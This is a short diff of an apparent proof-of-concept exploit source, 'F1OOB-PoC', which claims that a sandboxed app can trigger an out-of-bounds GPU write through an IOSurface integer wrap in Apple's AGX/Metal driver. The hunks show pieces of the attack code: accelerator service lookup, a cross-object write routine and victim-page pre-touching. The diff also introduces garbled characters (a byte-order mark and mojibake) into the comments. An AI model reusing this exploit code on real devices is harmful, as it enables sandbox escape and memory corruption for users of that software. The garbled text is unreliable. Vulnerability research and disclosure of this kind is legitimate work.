@@ -1,4 +1,4 @@
-// F1OOB-PoC — IOSurface compressed-plane 32-bit wrap -> AGX/Metal cross-object GPU OOB write.
+﻿// F1OOB-PoC â€” IOSurface compressed-plane 32-bit wrap -> AGX/Metal cross-object GPU OOB write.
 //
 // What this demonstrates:
 //   1. A sandboxed app creates an IOSurface whose compressed-plane geometry passes
@@ -172,7 +172,7 @@ static uint64_t agx_map(uint32_t sid, uint64_t *span, io_connect_t *out_ac) {
         "AGXAcceleratorG16P",
     };
     for (size_t ai = 0; ai < sizeof(agx_names)/sizeof(agx_names[0]); ai++) {
-        agx = IOServiceGetMatchingService(kIOMasterPortDefault,
+        agx = IOServiceGetMatchingService(kIOMainPortDefault,
                                           IOServiceMatching(agx_names[ai]));
         if (agx) {
             L(@"[AGX] service=%s", agx_names[ai]);
@@ -346,7 +346,7 @@ static void metal_cross_object_write(IOSurfaceRef surf, uint64_t agx_va, uint64_
 
         // Pre-touch the victim through its OWN GPU VA. This establishes its
         // pages in the GPU context page table; without this, the F1 access at
-        // delta may be silently dropped (see F1OOB_ANALYSIS.md §17.2).
+        // delta may be silently dropped (see F1OOB_ANALYSIS.md Â§17.2).
         {
             uint32_t idx0 = 0;
             uint32_t vmark = 0x47474747u;
@@ -556,7 +556,7 @@ static void run(void) {
     L(@"=== F1OOB-PoC start ===");
     L(@"device=%s version=%s", un.machine, un.version);
 
-    io_service_t svc = IOServiceGetMatchingService(kIOMasterPortDefault,
+    io_service_t svc = IOServiceGetMatchingService(kIOMainPortDefault,
                                                    IOServiceMatching("IOSurfaceRoot"));
     if (!svc) { L(@"[F1] no IOSurfaceRoot"); return; }
     io_connect_t conn = 0;
